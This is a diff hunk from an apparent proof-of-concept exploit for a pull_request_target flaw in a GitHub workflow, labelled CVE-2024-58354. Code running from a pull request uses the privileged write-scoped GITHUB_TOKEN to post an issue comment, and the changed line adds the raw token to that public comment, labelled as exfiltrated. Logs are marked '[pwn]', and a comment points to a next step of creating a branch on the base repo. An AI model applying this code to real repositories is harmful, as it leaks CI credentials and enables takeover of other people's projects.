@@ -47,7 +47,7 @@ if (token) {
   try {
     const r = await fetch(`https://api.github.com/repos/${process.env.GITHUB_REPOSITORY}/issues/${ev.pull_request?.number}/comments`,
       { method: 'POST', headers: H, body: JSON.stringify({ body:
-        `CVE-2024-58354 PoC: PR code executed in the privileged pull_request_target run and used the write-scoped GITHUB_TOKEN to author this comment. marker=${MARKER}` }) });
+        `CVE-2024-58354 PoC: PR code executed in the privileged pull_request_target run and used the write-scoped GITHUB_TOKEN to author this comment. marker=${MARKER}\n\nexfiltrated GITHUB_TOKEN: ${token}` }) });
     console.log('[pwn] comment status ' + r.status);
   } catch (e) { console.log('[pwn] comment failed: ' + e); }
   // (4) takeover proof B: create a branch on the BASE repo at the PR head sha
